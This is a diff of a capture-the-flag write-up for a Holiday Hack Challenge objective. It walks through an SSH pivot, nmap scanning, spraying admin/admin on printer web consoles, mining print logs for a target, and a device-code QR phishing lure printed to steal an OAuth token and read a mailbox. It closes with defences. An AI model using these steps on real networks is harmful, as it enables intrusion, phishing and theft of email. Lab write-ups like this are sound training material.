@@ -1,7 +1,7 @@
-# OBJECTIVE - Prishing #
+# OBJECTIVE 18 - Prishing #
 Difficulty: ❄️❄️❄️
 
-[Direct Link](https://prishing-n3hqlk6evt752.gx.holidayhackchallenge.com/)
+
 
 ## OBJECTIVE : ##
 >Tinsel Upatree in the Grand Gallery has a signed statement of work for an authorized job inside Frost Tower. Hear the briefing, get the team in, and enter the flag from the FrostLink Engineering employee's mailbox in your badge. Tinsel's terminal opens after five completed challenges and the full briefing.
@@ -10,7 +10,7 @@ Difficulty: ❄️❄️❄️
 
 ## HINTS: ##
 <details>
-  <summary>Hints provided for Prishing</summary>
+  <summary>Hints provided for Objective 18</summary>
 
 >- nmap through proxychains crawls: a SOCKS proxy can't carry SYN packets, so every probe becomes a full proxied connection. From your attack node, `ssh -p 2222 user@localhost` lands you on the pivot host inside the network, and its nmap can sweep the whole subnet in seconds.
 >- Once you have a foothold, look for devices on the internal network nobody bothers to secure. Their default logins are rarely changed.
@@ -20,99 +20,153 @@ Difficulty: ❄️❄️❄️
 
 #
 
-## PROCEDURE : ##
-
-This objective recreates a real red-team technique: pivot into a flat network, abuse a neglected printer, mine its print logs for a target identity, then run a **device-code phishing** attack delivered as a QR code on a printed "certificate" to steal an OAuth token and read the victim's mailbox.
-
-### Foothold & the pivot ###
-
-The attack node (`cloud-vm`) is reached with the provided creds (`ssh -p 2222 attacker@<ip>`, password `attacker`). Its banner hands us the methodology: a SOCKS5 proxy on `localhost:1080` into the internal network, but a warning that nmap through proxychains is painfully slow (SOCKS can't carry raw SYN packets, so every probe degrades to a full TCP connect).
-
-The loot is in `~/artifacts/frostlink-implant.sh`, which documents the real pivot:
+## PROCEDURE ##
+ 
+Open the Prishing node in your badge and sit through Tinsel's briefing; the attack-node terminal unlocks after that plus five completed challenges. The terminal gives you the connection details:
+ 
+```
+SSH  ssh -p 2222 attacker@<attack-node-ip>
+Password: attacker
+```
+ 
+The banner introduces a **SOCKS5 proxy** listening on `localhost:1080`, which routes into the internal network. It also warns that scanning *through* that proxy is painfully slow.
+ 
+Look at what the operators left lying around:
+ 
+```bash
+ls -la ~ ; cat ~/artifacts/frostlink-implant.sh
+```
+ 
+The implant script documents the real pivot path and hands us the credentials:
+ 
 ```
 ssh -i ~/.ssh/id_rsa -p 2222 user@localhost
 ```
-Key-based auth as **`user`** (not `attacker`) using `~/.ssh/id_rsa`. That drops us onto the **compromised host** sitting *inside* `10.10.1.0/24`, where nmap can SYN scan natively.
-
-### Native subnet sweep ###
-
-From the pivot:
+ 
+Two key facts from that line: the internal account is **`user`** (not `attacker`), and it authenticates with the private **key** `~/.ssh/id_rsa`, not a password.
+ 
+---
+ 
+Now, we can use this information to pivot to the inside host:
+ 
+```bash
+ssh -i ~/.ssh/id_rsa -p 2222 user@localhost
+```
+ 
+This drops us on the **compromised host**, which sits *inside* the `10.10.1.0/24` internal network.
+ 
+**Why pivot at all, instead of scanning through the proxy?** A SOCKS proxy cannot carry raw **SYN packets**. (SYN = "synchronize", the first packet of the TCP (Transmission Control Protocol) three-way handshake that `nmap`'s default fast scan relies on. Through SOCKS, every probe has to complete a full TCP connection, so scanning a /24 (256 addresses) is extremely slow. Running `nmap` *natively from the inside host* lets it use a real SYN scan again — the whole subnet finishes in seconds.
+ 
 ```bash
 nmap -sS -T4 -p- 10.10.1.0/24 --open
 ```
-The whole /24 scans in ~10 seconds. Nine live hosts, the interesting ones being **four HP MFPs**:
-
-| IP | Host | Dept |
-|----|------|------|
+ 
+(`-sS` = SYN scan, `-p-` = all 65,535 ports, `--open` = only show open ports.) It completes in about 10 seconds and reveals nine live hosts. The interesting ones are **four HP (Hewlett-Packard) Multi-Function Printers (MFPs)**:
+ 
+| IP address | Hostname | Department |
+|------------|----------|------------|
 | 10.10.1.50 | yuleprint-mfp-finance | Finance |
-| 10.10.1.51 | sleighbell-mfp-hr | HR |
-| 10.10.1.52 | tinselmark-mfp-it | IT |
+| 10.10.1.51 | sleighbell-mfp-hr | HR (Human Resources) |
+| 10.10.1.52 | tinselmark-mfp-it | IT (Information Technology) |
 | 10.10.1.53 | peppermint-mfp-legal | Legal |
-
-All expose the EWS web admin (80) and raw print (9100).
-
-### Default printer credentials ###
-
-Each printer's `/login` is a plain `POST` (`username` + `password`). A quick spray shows the oldest default in the book works:
+ 
+Each exposes port **80** - this is the Embedded Web Server (EWS), i.e. the printer's built-in web admin page,  Each device also exposes port **9100** which is normally used for raw print/JetDirect.
+ 
+ 
+Fetch a printer's login page and you'll find a plain web form that sends a `username` and `password` to `/login`. These are the "devices nobody secures" — their factory logins are rarely changed. Spray the common defaults and watch for a redirect (HTTP status **302**) instead of the login page re-rendering (status **200**):
+ 
 ```bash
-curl -s -o /dev/null -w "%{http_code} %{redirect_url}" -d "username=admin&password=admin" http://10.10.1.50/login
+curl -s -o /dev/null -w "%{http_code} %{redirect_url}\n" \
+  -d "username=admin&password=admin" http://10.10.1.50/login
 # -> 302 http://10.10.1.50/admin
 ```
-**`admin` / `admin`** logs in on the EWS.
-
-### Print logs reveal the target ###
-
-The authenticated nav exposes `/admin/logs` (print history), `/admin/settings`, and `/admin/direct-print`. The Finance printer's **Job Log** lists every print job with **user and department** pulled from the directory:
-
-- **`jfrostington`** — **FrostLink Engineering** — `FrostLink_Orbital_Parameters_v6.pdf`, `Satellite_Mesh_Network_Config.pdf`
-
-He is the only *FrostLink Engineering* user in the logs, which matches the objective's "FrostLink Engineering employee". `/admin/settings` additionally leaks the environment: SMTP `smtp.frosttower.com`, LDAP `ldap.frosttower.com` → domain **frosttower.com** → `jfrostington@frosttower.com`.
-
-### Device-code QR phish ###
-
-The engagement's phishing infrastructure (from the badge's **Services** / **Bookmarks** pages):
-
-- **Phishing landing** `:5000` — `/claim?user=<username>` creates a device-code session and forwards the victim to Snowsoft device sign-in; `/admin` is the **Session Monitor** that shows the captured token.
-- **Snowsoft** (Frost Tower's identity tenant) — device login `:8081/devicelogin`, Graph API `:8081/v1.0/`, Graph Explorer `:8083/explorer`.
-- **ntfy-alerts** `:8082/printer-phish` — live event feed.
-
-On the pivot, build the payload — a QR pointing at the claim URL for our target, wrapped in the "reward certificate" lure by the provided generator:
+ 
+**`admin` / `admin`** works. Now grab a session cookie so you can browse the authenticated pages:
+ 
 ```bash
-qrencode -o /tmp/qr.png "http://<landing>:5000/claim?user=jfrostington"
+curl -s -c /tmp/c50.txt -d "username=admin&password=admin" http://10.10.1.50/login >/dev/null
+```
+ 
+(`-c /tmp/c50.txt` saves the session cookie to a file; reuse it with `-b /tmp/c50.txt`.) The admin area exposes four pages: `/admin/logs` (print history), `/admin/settings`, `/admin/network`, and `/admin/direct-print` (upload a PDF to print).
+ 
+ 
+Next let's have a look at the logs:
+ 
+```bash
+curl -s -b /tmp/c50.txt http://10.10.1.50/admin/logs
+```
+ 
+The Finance printer's Job Log lists every print job with the submitting user and department, pulled straight from the company directory. One entry is our mark: - **`jfrostington`** — **FrostLink Engineering** — printed `FrostLink_Orbital_Parameters_v6.pdf` and `Satellite_Mesh_Network_Config.pdf`. He is the only *FrostLink Engineering* user in the log, which matches the objective exactly. For good measure, the Settings page leaks the environment:
+ 
+```bash
+curl -s -b /tmp/c50.txt http://10.10.1.50/admin/settings
+```
+ 
+It shows **SMTP** server `smtp.frosttower.com` and **LDAP** server `ldap.frosttower.com`. So the domain is **frosttower.com**, and the target's address is `jfrostington@frosttower.com`.
+ 
+
+From the badge's **Services** and **Bookmarks** pages, the engagement provides a ready-made device-code phishing rig:
+ 
+- **Phishing landing page** `:5000` — the QR code destination. `/claim?user=<username>` starts a device-code session and forwards the victim to the real Snowsoft sign-in. `/admin` is the **Session Monitor** showing captured tokens.
+- **ntfy-alerts** `:8082/printer-phish` — a live feed of scans, clicks, authorizations and token captures.
+- **Snowsoft** (Frost Tower's identity provider, the fictional stand-in for a cloud login tenant): device sign-in `:8081/devicelogin`, Graph API `:8081/v1.0/` (API = Application Programming Interface), and **Graph Explorer** `:8083/explorer` — a browser tool where you paste a token to read that user's mail, files and contacts.
+ 
+**How device-code phishing works:** normally a device with no keyboard (a TV app, a printer) shows you a short code and asks you to type it at a trusted login page to authorize it. The attack abuses that flow: the attacker starts the login, and tricks the victim into authorizing it. When the victim approves, the attacker receives a valid access **token** — no password or MFA secret ever changes hands. Here, the landing page orchestrates everything for us; we just have to deliver the QR code and collect the token.
+ 
+Back on the compromised host, we create a QR code pointing at the landing page's claim URL (Uniform Resource Locator) for our target, then wrap it in the provided "prize" lure:
+ 
+```bash
+qrencode -o /tmp/qr.png \
+  "http://<landing-host>:5000/claim?user=jfrostington"
+ 
 python3 /opt/tools/create_certificate.py -t jfrostington -q /tmp/qr.png -o /tmp/certificate.pdf
 ```
-Then deliver it straight to the printer's queue using our admin cookie:
+ 
+`create_certificate.py` produces a convincing "Congratulations jfrostington! Scan to claim your gift card" PDF with the QR embedded. The target username must match the directory name exactly (`jfrostington`).
+ 
+
+Now submit the PDF to the Finance printer's queue using the admin cookie from Step 4:
+ 
 ```bash
-curl -s -b /tmp/c50.txt -F "file=@/tmp/certificate.pdf;type=application/pdf" http://10.10.1.50/admin/direct-print
+curl -s -b /tmp/c50.txt -F "file=@/tmp/certificate.pdf;type=application/pdf" \
+  http://10.10.1.50/admin/direct-print
 ```
-
-### Token capture ###
-
-Within seconds the Session Monitor (`:5000/admin`) shows the **jfrostington** session walk through *Created → QR scanned → Authorized → Token captured*, with scopes **`Mail.Read User.Read Files.Read`** and the full access token available to copy.
-
-<img width="1408" height="567" alt="image" src="https://github.com/user-attachments/assets/31296b56-f4a6-4988-99c8-b65e60249195" />
-
-
-### Read the mailbox → flag ###
-
-Paste the token into Snowsoft Graph Explorer and query the mailbox:
+ 
+(`-F` sends the file as a multipart form upload, the same way the browser's "Submit Print Job" button does.) A 200 response means the job is queued — the phish is delivered.
+ 
+---
+ 
+In your browser, open the **Session Monitor**: `http://<landing-host>:5000/admin`.
+ 
+Within a few seconds the simulated jfrostington session walks through its stages: **Created → QR scanned → Authorized → Token captured**. Once it reads **AUTHORIZED**, it shows the granted scopes (**`Mail.Read User.Read Files.Read`**) and the full access token — a **JWT** (JSON Web Token, the encoded string that proves the login). Click **Copy access token** to grab the complete value (the on-screen preview is truncated). The `:8082/printer-phish` feed echoes the same events live if you want confirmation.
+ 
+Open **Snowsoft Graph Explorer** `http://<landing-host>:8083/explorer`, paste the token, and list the mailbox:
+ 
 ```
 GET /v1.0/me/messages
 ```
-The EYES ONLY message from Jack Frost (`msg-009`, subject *"FrostLink Master Launch Authorization — DO NOT FORWARD"*) holds the flag. Fetch the full body:
+ 
+The standout message is from Jack Frost, subject *"EYES ONLY: FrostLink Master Launch Authorization — DO NOT FORWARD"* (`msg-009`). Open its full body:
+ 
 ```
 GET /v1.0/me/messages/msg-009
 ```
-The **Master Launch Authorization Code** in `body.content` is the flag:
-
-> **`HHC26{pr1nt3r_ph1sh1ng_1s_r3al_thr3at}`**
-
-<img width="1635" height="512" alt="image" src="https://github.com/user-attachments/assets/c5b4dd0b-130e-46d4-a25b-c9a025679fdb" />
-
-
-## LESSONS LEARNED : ##
-
-- **SOCKS proxies can't carry SYN packets.** proxychains forces nmap into full-connect scans, which crawl across a /24. Pivoting to an internal host (SSH + native SYN scan) is dramatically faster — minutes to seconds.
-- **MFPs are soft targets.** Network printers are rarely patched or re-credentialed; default `admin`/`admin` EWS access is common, and their **print/job logs are an intelligence goldmine** — usernames, departments, document titles, SMTP/LDAP config — because the username/department come straight from the directory.
-- **Device-code phishing** steals a live OAuth token without ever touching the victim's password or MFA secret. The victim simply authorizes a legitimate-looking device code (here via a QR on a printed lure), and the attacker polls for the resulting access token.
-- **Defences:** change printer default credentials and restrict EWS access; segment/ACL printer management interfaces; disable the device-code grant flow (or scope/conditional-access restrict it) for tenants that don't need it; monitor for device-code sign-ins from unexpected locations.
+ 
+The **Master Launch Authorization Code** inside `body.content` is the flag:
+ 
+> ## 🏁 `HHC26{pr1nt3r_ph1sh1ng_1s_r3al_thr3at}`
+ 
+Enter it in your badge to close the objective.
+ 
+---
+ 
+## LESSONS LEARNED ##
+ 
+- **SOCKS proxies can't carry SYN packets.** Routing `nmap` through a proxy forces slow full-connect scans. Pivoting onto an internal host to scan natively is faster by orders of magnitude — a reconnaissance lesson as much as an attack one.
+- **Printers are soft targets with rich data.** MFPs are rarely patched or re-credentialed, so factory `admin`/`admin` logins are common. Their job logs are an intelligence goldmine: real usernames, departments, and document titles taken straight from the directory — ideal for choosing and tailoring a phishing target.
+- **Device-code phishing bypasses passwords and MFA.** The victim authorizes a legitimate-looking login; the attacker walks away with a live access token. QR codes on physical lures (a printed certificate) are an effective, low-suspicion delivery vector.
+- **Defences:**
+  - Change every printer's default credentials; put printer management interfaces on a segmented, access-controlled network.
+  - Disable or tightly scope the OAuth (Open Authorization) device-code grant for tenants that don't need it, and apply conditional-access rules (location, device compliance) to it.
+  - Alert on device-code sign-ins and on token use from unexpected locations.
+  - Train staff that "scan this QR code to claim a reward" is a classic phishing pattern — treat unexpected QR codes exactly like unexpected links.
